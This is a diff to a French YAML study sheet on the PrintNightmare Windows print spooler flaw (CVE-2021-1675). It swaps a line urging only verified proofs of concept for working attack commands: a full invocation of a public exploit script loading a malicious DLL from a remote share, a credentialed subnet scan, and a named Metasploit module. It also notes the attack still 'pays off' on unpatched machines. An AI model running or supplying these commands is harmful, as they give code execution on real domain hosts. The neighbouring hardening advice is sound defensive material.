@@ -35,4 +35,6 @@ sections:
       - "**Parade** : correctifs de 2021, `RestrictDriverInstallationToAdministrators`, arrêter le spooler partout où il est inutile."
   - titre: Outils
     points:
-      - "PoC publics multiples depuis juin-juillet 2021 — citer des PoC vérifiés uniquement ; fiche de compréhension."
+
+      - "`./CVE-2021-1675.py 'domaine.lab/utilisateur:motdepasse@10.0.0.10' '\\\\10.0.0.50\\partage\\mal.dll'` (cube0x0) — `AddPrinterDriverEx` avec une DLL distante ; scanner : `itwasalladream -u utilisateur -p motdepasse -d domaine.lab 10.0.0.0/24` (byt3bl33d3r)."
+      - "Local : `calebstewart/CVE-2021-1675` (LPE) ; Metasploit `exploit/windows/dcerpc/cve_2021_1675_printnightmare`. Correctifs de juin et juillet 2021, encore rentable sur les postes non patchés ou avec `RestrictDriverInstallationToAdministrators` à 0."
